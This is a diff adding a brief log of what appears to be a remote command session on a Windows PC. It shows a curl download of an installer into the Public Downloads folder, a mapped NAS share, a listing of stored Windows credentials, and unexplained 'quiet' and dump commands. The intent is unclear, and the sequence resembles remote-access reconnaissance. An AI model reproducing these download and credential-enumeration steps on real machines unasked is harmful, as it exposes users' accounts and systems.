@@ -1,0 +1,25 @@
+> limit 300  [0.0 s]
+> psu curl.exe -sL --retry 3 -o C:\Users\Public\Downloads\rs114.exe https://github.com/Clatir/RegulatedSpace/releases/download/v1.1.4/RegulatedSpace-Setup.e …  [19.0 s]
+114682441
+Nowe połączenia zostaną zapamiętane.
+
+
+Stan       Lokalny     Zdalny                    Sieć
+
+-------------------------------------------------------------------------------
+OK           N:        \\nas\dane                Microsoft Windows Network
+Polecenie zostało wykonane pomyślnie.
+
+
+Currently stored credentials:
+
+    Target: WindowsLive:target=virtualapp/didlogical
+    Type: Generic 
+    User: 02aheqlhnbrfmzjd
+    Local machine persistence
+    
+    Target: Domain:target=nas
+    Type: Domain Password
+    User: nas
+> spokoj 40  [1.3 s]
+> zrzut   [0.1 s]
